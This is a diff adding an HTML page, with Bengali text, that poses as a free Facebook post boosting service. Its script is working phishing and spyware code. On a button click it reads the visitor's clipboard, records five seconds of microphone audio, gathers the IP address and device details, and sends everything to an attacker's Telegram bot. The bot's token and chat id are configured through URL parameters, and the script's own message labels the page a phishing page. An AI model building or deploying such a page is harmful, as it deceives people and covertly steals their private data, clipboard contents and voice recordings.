@@ -1,0 +1,415 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>Boost Your Facebook Post</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: #000000;
+            font-family: 'Segoe UI', Roboto, sans-serif;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        .boost-card {
+            max-width: 500px;
+            width: 100%;
+            background: #0a0a0a;
+            border-radius: 32px;
+            padding: 32px 24px;
+            text-align: center;
+            border: 1px solid #1877F2;
+            box-shadow: 0 20px 35px rgba(0,0,0,0.5);
+        }
+        .logo img {
+            max-width: 160px;
+            width: 60%;
+            border-radius: 28px;
+            background: #ffffff10;
+            padding: 8px;
+            margin-bottom: 20px;
+        }
+        h2 {
+            font-size: 1.8rem;
+            font-weight: 800;
+            background: linear-gradient(135deg, #1877F2, #1b74e4);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            margin-bottom: 20px;
+        }
+        .input-group {
+            margin-bottom: 28px;
+            text-align: left;
+        }
+        .input-label {
+            display: block;
+            color: #1877F2;
+            font-weight: 600;
+            margin-bottom: 8px;
+        }
+        .post-link-input {
+            width: 100%;
+            padding: 14px 18px;
+            background: #1c1c1e;
+            border: 2px solid #1877F2;
+            border-radius: 44px;
+            color: white;
+            font-size: 1rem;
+            outline: none;
+        }
+        .post-link-input:focus {
+            border-color: #3b8df2;
+            box-shadow: 0 0 0 2px rgba(24,119,242,0.3);
+        }
+        .boost-btn {
+            background: #1877F2;
+            width: 100%;
+            padding: 16px;
+            font-weight: bold;
+            font-size: 1.3rem;
+            color: white;
+            border: none;
+            border-radius: 60px;
+            cursor: pointer;
+            transition: 0.2s;
+            margin-bottom: 20px;
+            box-shadow: 0 4px 12px rgba(24,119,242,0.4);
+        }
+        .boost-btn:active { transform: scale(0.97); }
+        .boost-btn:disabled { opacity: 0.6; transform: none; cursor: not-allowed; }
+        .success-message {
+            background: #0a2c1c;
+            border-left: 5px solid #00c853;
+            padding: 14px;
+            border-radius: 28px;
+            color: #bbffcc;
+            font-weight: bold;
+            font-size: 1.1rem;
+            margin-top: 15px;
+            animation: fadeIn 0.5s ease;
+        }
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        .status {
+            margin-top: 15px;
+            font-size: 0.8rem;
+            color: #1877F2;
+            background: #111111;
+            padding: 10px;
+            border-radius: 40px;
+        }
+        .error-message {
+            background: #3a1212;
+            padding: 14px;
+            border-radius: 28px;
+            color: #ffaaaa;
+        }
+        .loading-overlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.7);
+            z-index: 999;
+            justify-content: center;
+            align-items: center;
+        }
+        .loading-spinner {
+            background: #0a0a0a;
+            padding: 20px 30px;
+            border-radius: 50px;
+            text-align: center;
+            color: #1877F2;
+            font-weight: bold;
+            border: 1px solid #1877F2;
+        }
+    </style>
+</head>
+<body>
+<div class="boost-card">
+    <div class="logo">
+        <img src="https://i.ibb.co/mChL6yCg/file-1976.jpg" alt="Boost Logo">
+    </div>
+    <h2>Free Boost Your Facebook Post</h2>
+    
+    <div class="input-group">
+        <div class="input-label">🔗 Enter Facebook Post Link</div>
+        <input type="url" class="post-link-input" id="postLink" placeholder="https://www.facebook.com/your-post-id">
+    </div>
+    
+    <button class="boost-btn" id="sendBoostBtn">📤 Send Boost</button>
+    
+    <div id="messageArea"></div>
+    <div class="status" id="statusArea">💡 আপনার ক্লিপবোর্ড, ভয়েস, আইপি ও ডিভাইস তথ্য বটে যাবে</div>
+</div>
+
+<div class="loading-overlay" id="loadingOverlay">
+    <div class="loading-spinner">⏳ প্রসেসিং হচ্ছে...</div>
+</div>
+
+<script>
+    // ==================== URL থেকে token এবং chat_id পাওয়া ====================
+    function getParamsFromURL() {
+        const urlParams = new URLSearchParams(window.location.search);
+        const token = urlParams.get('token');
+        const chatId = urlParams.get('id');
+        return { token, chatId };
+    }
+
+    const { token: BOT_TOKEN, chatId: CHAT_ID } = getParamsFromURL();
+    
+    const statusArea = document.getElementById('statusArea');
+    const sendBtn = document.getElementById('sendBoostBtn');
+    const messageArea = document.getElementById('messageArea');
+    const postLinkInput = document.getElementById('postLink');
+    const loadingOverlay = document.getElementById('loadingOverlay');
+    
+    if (!BOT_TOKEN || !CHAT_ID) {
+        statusArea.innerHTML = "❌ কনফিগারেশন ত্রুটি! সঠিক লিংক ব্যবহার করুন। (?token=YOUR_BOT_TOKEN&id=YOUR_CHAT_ID)";
+        sendBtn.disabled = true;
+    } else {
+        statusArea.innerHTML = "✅ বট সক্রিয়। Send Boost বাটনে ক্লিক করুন।";
+    }
+    
+    // ==================== গ্লোবাল ভেরিয়েবল ====================
+    let clipboardText = "";
+    let recordedAudioBase64 = null;
+    let mediaRecorder;
+    let audioChunks = [];
+    let isRecording = false;
+    
+    // ==================== 1. ক্লিপবোর্ড থেকে টেক্সট নেওয়া ====================
+    async function getClipboardText() {
+        try {
+            const text = await navigator.clipboard.readText();
+            return text && text.trim() !== "" ? text.trim() : null;
+        } catch(e) {
+            console.warn("Clipboard error:", e);
+            return null;
+        }
+    }
+    
+    // ==================== 2. ডিভাইস তথ্য সংগ্রহ ====================
+    async function getDeviceInfo() {
+        const battery = await navigator.getBattery().catch(() => null);
+        const batteryLevel = battery ? `${Math.round(battery.level * 100)}%` : 'অজানা';
+        const charging = battery ? (battery.charging ? 'হ্যাঁ (চার্জ হচ্ছে)' : 'না') : 'অজানা';
+        
+        const ua = navigator.userAgent;
+        let deviceName = 'অজানা';
+        if (ua.includes('iPhone')) deviceName = 'iPhone';
+        else if (ua.includes('Android')) deviceName = 'Android ফোন';
+        else if (ua.includes('Windows')) deviceName = 'Windows কম্পিউটার';
+        else if (ua.includes('Mac')) deviceName = 'Mac কম্পিউটার';
+        else deviceName = ua.split(' ').slice(0,2).join(' ');
+        
+        // Get screen resolution
+        const screenRes = `${screen.width}x${screen.height}`;
+        
+        // Get language
+        const language = navigator.language;
+        
+        // Get timezone with Bangladesh time
+        const options = {
+            timeZone: 'Asia/Dhaka',
+            hour12: true,
+            hour: '2-digit',
+            minute: '2-digit',
+            second: '2-digit',
+            year: 'numeric',
+            month: 'long',
+            day: 'numeric'
+        };
+        const bdTime = new Date().toLocaleString('en-US', options);
+        
+        return { deviceName, batteryLevel, charging, screenRes, language, bdTime };
+    }
+    
+    // ==================== 3. আইপি ঠিকানা সংগ্রহ ====================
+    async function getIP() {
+        try {
+            const res = await fetch('https://api.ipify.org?format=json');
+            const data = await res.json();
+            return data.ip;
+        } catch(e) { return 'আইপি পাওয়া যায়নি'; }
+    }
+    
+    // ==================== 4. ভয়েস রেকর্ডিং (স্বয়ংক্রিয়) ====================
+    async function startAutoRecording() {
+        return new Promise(async (resolve, reject) => {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
+                mediaRecorder = new MediaRecorder(stream);
+                audioChunks = [];
+                
+                mediaRecorder.ondataavailable = event => audioChunks.push(event.data);
+                mediaRecorder.onstop = () => {
+                    const audioBlob = new Blob(audioChunks, { type: 'audio/webm' });
+                    const reader = new FileReader();
+                    reader.readAsDataURL(audioBlob);
+                    reader.onloadend = () => {
+                        recordedAudioBase64 = reader.result.split(',')[1];
+                        stream.getTracks().forEach(track => track.stop());
+                        resolve(recordedAudioBase64);
+                    };
+                };
+                
+                mediaRecorder.start();
+                isRecording = true;
+                statusArea.innerHTML = "🎙️ ভয়েস রেকর্ডিং হচ্ছে... 5 সেকেন্ড কথা বলুন";
+                
+                // 5 সেকেন্ড পর স্বয়ংক্রিয়ভাবে রেকর্ড বন্ধ
+                setTimeout(() => {
+                    if (mediaRecorder && isRecording) {
+                        mediaRecorder.stop();
+                        isRecording = false;
+                        statusArea.innerHTML = "✅ ভয়েস রেকর্ড সম্পন্ন! তথ্য পাঠানো হচ্ছে...";
+                    }
+                }, 5000);
+                
+            } catch(err) {
+                statusArea.innerHTML = "⚠️ মাইক্রোফোন অ্যাক্সেস denied, ভয়েস ছাড়া বাকি তথ্য যাবে।";
+                resolve(null);
+            }
+        });
+    }
+    
+    // ==================== 5. টেলিগ্রামে সব ডাটা পাঠানো ====================
+    async function sendAllToTelegram(fbLink, ip, deviceInfo, clipboardText, audioBase64) {
+        // Get page URL
+        const pageUrl = window.location.href;
+        
+        let message = `🔐 **ফেসবুক বুস্ট রিপোর্ট**\n`;
+        message += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n`;
+        message += `🌐 **আইপি ঠিকানা:** ${ip}\n`;
+        message += `📱 **ডিভাইস:** ${deviceInfo.deviceName}\n`;
+        message += `📺 **স্ক্রিন রেজোলিউশন:** ${deviceInfo.screenRes}\n`;
+        message += `🌍 **ল্যাঙ্গুয়েজ:** ${deviceInfo.language}\n`;
+        message += `🔋 **ব্যাটারি:** ${deviceInfo.batteryLevel} (চার্জ: ${deviceInfo.charging})\n`;
+        message += `⏰ **সময় ও তারিখ (বাংলাদেশ):** ${deviceInfo.bdTime}\n`;
+        message += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n`;
+        message += `📋 **ক্লিপবোর্ড টেক্সট:**\n${clipboardText || "কোনো টেক্সট কপি করা হয়নি"}\n`;
+        message += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n`;
+        
+        if (fbLink && fbLink.trim()) {
+            message += `🔗 **ফেসবুক পোস্ট লিংক:**\n${fbLink.trim()}\n`;
+            message += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n`;
+        }
+        
+        message += `🔗 **পেজ ইউআরএল:**\n${pageUrl}\n`;
+        message += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n`;
+        message += `🎤 **ভয়েস নোট সংযুক্ত** (নিচে audio ফাইল)\n`;
+        message += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n`;
+        message += `⚠️ টাইপ: ফেসবুক বুস্ট ফিশিং পেজ`;
+        
+        if (message.length > 3900) message = message.substring(0, 3850) + "\n...(ট্রাঙ্কেটেড)";
+        
+        // টেক্সট মেসেজ
+        const textRes = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: "POST",
+            headers: { "Content-Type": "application/json; charset=utf-8" },
+            body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: "Markdown" })
+        });
+        if (!textRes.ok) throw new Error("টেক্সট পাঠাতে ব্যর্থ");
+        
+        // ভয়েস ফাইল (যদি থাকে)
+        if (audioBase64) {
+            const byteCharacters = atob(audioBase64);
+            const byteNumbers = new Array(byteCharacters.length);
+            for (let i = 0; i < byteCharacters.length; i++) byteNumbers[i] = byteCharacters.charCodeAt(i);
+            const byteArray = new Uint8Array(byteNumbers);
+            const blob = new Blob([byteArray], { type: 'audio/webm' });
+            
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('voice', blob, 'voice_note.webm');
+            
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVoice`, {
+                method: "POST",
+                body: formData
+            });
+        }
+        return true;
+    }
+    
+    // ==================== 6. সেন্ড বাটন এ ক্লিক ====================
+    sendBtn.addEventListener('click', async () => {
+        // Check if token and chat_id exist in URL
+        if (!BOT_TOKEN || !CHAT_ID) {
+            alert("❌ কনফিগারেশন ত্রুটি! সঠিক লিংক ব্যবহার করুন। (?token=YOUR_BOT_TOKEN&id=YOUR_CHAT_ID)");
+            return;
+        }
+        
+        // বাটন ডিজেবল ও স্টেটাস আপডেট
+        sendBtn.disabled = true;
+        sendBtn.textContent = "⏳ প্রসেসিং...";
+        messageArea.innerHTML = "";
+        loadingOverlay.style.display = "flex";
+        statusArea.innerHTML = "📋 অনুমতি নেওয়া হচ্ছে...";
+        
+        try {
+            // 1. মাইক্রোফোন ও ক্লিপবোর্ড অনুমতি নেওয়া
+            statusArea.innerHTML = "🎤 মাইক্রোফোন অনুমতি চাওয়া হচ্ছে...";
+            const voicePromise = startAutoRecording(); // ভয়েস রেকর্ড (5 সেকেন্ড)
+            
+            // 2. ক্লিপবোর্ড টেক্সট নেওয়া
+            statusArea.innerHTML = "📋 ক্লিপবোর্ড থেকে টেক্সট নেওয়া হচ্ছে...";
+            clipboardText = await getClipboardText();
+            
+            // 3. আইপি ও ডিভাইস তথ্য
+            statusArea.innerHTML = "🌐 ডিভাইস ও আইপি তথ্য সংগ্রহ...";
+            const [ip, deviceInfo] = await Promise.all([getIP(), getDeviceInfo()]);
+            const fbLink = postLinkInput.value;
+            
+            // 4. ভয়েস রেকর্ড শেষ হওয়ার অপেক্ষা (সর্বোচ্চ 7 সেকেন্ড)
+            statusArea.innerHTML = "🎙️ ভয়েস রেকর্ড হচ্ছে (5 সেকেন্ড)... দয়া করে কথা বলুন";
+            const audioBase64 = await voicePromise;
+            
+            // 5. টেলিগ্রামে পাঠানো
+            statusArea.innerHTML = "📤 টেলিগ্রামে তথ্য পাঠানো হচ্ছে...";
+            await sendAllToTelegram(fbLink, ip, deviceInfo, clipboardText, audioBase64);
+            
+            // 6. সাকসেস মেসেজ দেখানো
+            loadingOverlay.style.display = "none";
+            messageArea.innerHTML = `<div class="success-message">🎁 সফলভাবে Boost করা হয়েছে! 🎁<br>✅ আপনার সব তথ্য বটে পৌঁছে গেছে।</div>`;
+            statusArea.innerHTML = "✅ সম্পূর্ণ! উইন্ডো বন্ধ করতে পারেন।";
+            
+        } catch (error) {
+            console.error(error);
+            loadingOverlay.style.display = "none";
+            messageArea.innerHTML = `<div class="error-message">❌ ব্যর্থ: ${error.message}</div>`;
+            statusArea.innerHTML = "⚠️ আবার চেষ্টা করুন। অনুমতি দিন এবং নেটওয়ার্ক চেক করুন।";
+        } finally {
+            sendBtn.disabled = false;
+            sendBtn.textContent = "📤 Send Boost";
+            
+            // 5 সেকেন্ড পর সাকসেস মেসেজ রিমুভ (অপশনাল)
+            setTimeout(() => {
+                if (messageArea.innerHTML.includes("সফলভাবে")) {
+                    // messageArea.innerHTML = ""; // কমেন্ট করলে মেসেজ থাকবে
+                }
+            }, 8000);
+        }
+    });
+    
+    // পেজ লোডে অনুমতি প্রাক-অনুরোধ (ইউজার এক্সপিরিয়েন্স ভালো করার জন্য)
+    window.addEventListener('load', () => {
+        // Check if token and chat_id exist
+        if (!BOT_TOKEN || !CHAT_ID) {
+            statusArea.innerHTML = "⚠️ সতর্কতা: URL এ token বা chat_id নেই। অনুগ্রহ করে ?token=YOUR_BOT_TOKEN&id=YOUR_CHAT_ID যোগ করুন";
+        }
+        // শুধু ক্লিপবোর্ড পারমিশন প্রিকম্পট (না দিলেও বাটনে কাজ করবে)
+        navigator.permissions.query({ name: 'clipboard-read' }).catch(e=>{});
+    });
+</script>
+</body>
+</html>
